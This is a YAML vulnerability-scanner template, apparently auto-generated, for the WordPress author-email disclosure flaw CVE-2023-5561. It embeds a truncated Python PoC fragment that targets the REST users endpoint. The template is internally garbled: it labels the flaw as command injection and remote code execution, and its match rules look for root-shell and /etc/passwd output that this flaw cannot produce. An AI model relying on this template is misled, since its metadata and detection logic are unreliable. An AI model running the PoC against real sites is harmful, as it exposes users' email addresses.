@@ -1,0 +1,121 @@
+Id:
+VulnIde: 'vuln-Tss-5931'
+Name: 'WP &lt; 6.3.2 - 未经身份验证的帖子作者电子邮件泄露 (CVE-2023-5561)'
+CVEId: 'CVE-2023-5561'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/vulnerability/19380917-4c27-4095-abf1-eba6f913b441/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】WP &lt; 6.3.2 - 未经身份验证的帖子作者电子邮件泄露 (CVE-2023-5561)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE—2023 — 5561 — PoC%3C/h1%3E
+  %3Cp%3EWordPress没有正确限制可通过REST API搜索的用户字段，从而允许未经身份验证的攻击者识别通过Oracle风格攻击在受影响网站上发布公共帖子的用户的电子邮件地址%3C/p%3E
+  %3Cp%3E资料来源 ：%3Cbr%3E
+  %3Ca href="https://wpscan.com/vulnerability/19380917-4c27-4095-abf1-eba6f913b441/"%3Ehttps://wpscan.com/vulnerability/19380917-4c27-4095-abf1-eba6f913b441/%3C/a%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2023-5561-PoC
+  WordPress does not properly restrict which user fields are searchable via the REST API, allowing unauthenticated attackers to discern the email addresses of users who have published public posts on an affected website via an Oracle style attack
+  Source:
+  https://wpscan.com/vulnerability/19380917-4c27-4095-abf1-eba6f913b441/
+  from multiprocessing import Pool
+  import requests
+  import string
+  import json
+  import sys
+  if len(sys.argv) != 2:
+   print(f'USAGE: {sys.argv[0]} <target site root url>')
+   sys.exit()
+  url = sys.argv[1].rstrip('/') + '/wp-json/wp/v2/users'
+  known_users = {}
+  user_suffixes = []
+  current_suffix = '@'
+  headers = { 'Content-Type': 'application/json', 'User-Agent': 'Mozilla/5.0 (Windows NT 10.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/42.0.2311.135 Safari/537.36 Edge/12.10136' }
+  def bruteforce_search(txt
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10764）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110764
+  https://github.com/pog007/CVE-2023-5561-PoC
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WP &lt; 6.3.2 - 未经身份验证的帖子作者电子邮件泄露 (CVE-2023-5561)
+    Description: |
+      【语料描述】WP &lt; 6.3.2 - 未经身份验证的帖子作者电子邮件泄露 (CVE-2023-5561)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE—2023 — 5561 — PoC%3C/h1%3E
+      %3Cp%3EWordPress没有正确限制可通过REST API搜索的用户字段，从而允许未经身份验证的攻击者识别通过Oracle风格攻击在受影响网站上发布公共帖子的用户的电子邮件地址%3C/p%3E
+      %3Cp%3E资料来源 ：%3Cbr%3E
+      %3Ca href="https://wpscan.com/vulnerability/19380917-4c27-4095-abf1-eba6f913b441/"%3Ehttps://wpscan.com/vulnerability/19380917-4c27-4095-abf1-eba6f913b441/%3C/a%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2023-5561-PoC
+      WordPress does not properly restrict which user fields are searchable via the REST API, allowing unauthenticated attackers to discern the email addresses of users who have published public posts on an affected website via an Oracle style attack
+      Source:
+      https://wpscan.com/vulnerability/19380917-4c27-4095-abf1-eba6f913b441/
+      from multiprocessing import Pool
+      import requests
+      import string
+      import json
+      import sys
+      if len(sys.argv) != 2:
+       print(f'USAGE: {sys.argv[0]} <target site root url>')
+       sys.exit()
+      url = sys.argv[1].rstrip('/') + '/wp-json/wp/v2/users'
+      known_users = {}
+      user_suffixes = []
+      current_suffix = '@'
+      headers = { 'Content-Type': 'application/json', 'User-Agent': 'Mozilla/5.0 (Windows NT 10.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/42.0.2311.135 Safari/537.36 Edge/12.10136' }
+      def bruteforce_search(txt
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10764）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10764)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10764). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
